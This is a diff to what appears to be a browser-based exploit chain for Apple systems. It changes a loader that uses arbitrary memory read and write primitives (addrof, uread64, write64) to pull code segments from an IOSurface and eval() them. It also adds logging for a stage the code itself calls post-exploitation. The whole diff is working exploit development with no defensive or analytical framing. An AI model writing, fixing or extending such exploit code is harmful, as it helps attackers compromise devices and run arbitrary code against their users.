@@ -8012,8 +8012,11 @@
     LOG(`[MPD] SEG-EVAL: all ${segments.length} segments written to IOSurface`);
     // Step 3: Create loader CFString that reads segments from IOSurface and eval()s each one
     let loader_script = `(function() {
+  var _fob = 0n;
+  try { _fob = uread64(addrof(func_offsets_array) + 0x10n); } catch(e) {}
   var _surf = 0n;
-  try { _surf = uread64(func_offsets_array + 14n * 0x8n); } catch(e) {}
+  try { _surf = uread64(_fob + 14n * 0x8n); } catch(e) {}
+  if (!_surf) return;
   try { write64(_surf + 0x3F00n, 0x5345473130303030n); } catch(e) {} // SEG1000
   var _hdr = _surf + 0x3800n;
   var n_seg = Number(uread64(_hdr));
@@ -8023,7 +8026,7 @@
     // Read segment from IOSurface directly using uread64 (8 bytes at a time)
     var code = "";
     for (var j = 0n; j < BigInt(seg_len); j += 8n) {
-      var val = uread64(seg_off + j);
+      var val = uread64(_surf + seg_off + j);
       for (var k = 0n; k < 8n; k++) {
         var b = Number((val >> (k * 8n)) & 0xFFn);
         if (b === 0) continue; // skip null bytes (padding)
@@ -8099,7 +8102,20 @@
         case 0x4242424242424242n: LOG("[MPD] pe_main: Post-Exploitation stage reached [BBBB]"); break;
         case 0x4343434343434343n: LOG("[MPD] pe_main: webpack bundle done [CCCC]"); break;
         case 0x4444444444444444n: LOG("[MPD] pe_main: reached exit/complete [DDDD]"); break;
-        case 0x4552524f52454545n: LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]"); break;
+        case 0x4552524f52454545n: {
+      LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]");
+      // Read error details from IOSurface
+      let err_seg = uread64(surface_address + 0x3F20n);
+      let err_str_bytes = [];
+      for (let ei = 0n; ei < 32n; ei++) {
+        let b = uread8(surface_address + 0x3F28n + ei);
+        if (b === 0n) break;
+        err_str_bytes.push(Number(b));
+      }
+      let err_str = String.fromCharCode(...err_str_bytes);
+      LOG(`[MPD] SEG-EVAL error: segment=${err_seg} error="${err_str}"`);
+      break;
+    }
         case 0x444941475f4f4b6en: LOG("[MPD] pe_main: DIAG_OK (pe_diag leftover)"); break;
         case 0x4545454545454545n: LOG("[MPD] pe_main: EEEE (pe_diag exception leftover)"); break;
         case 0x4c4f414445523100n: LOG("[MPD] pe_main: IOSurface loader started [LOADER1]"); break;
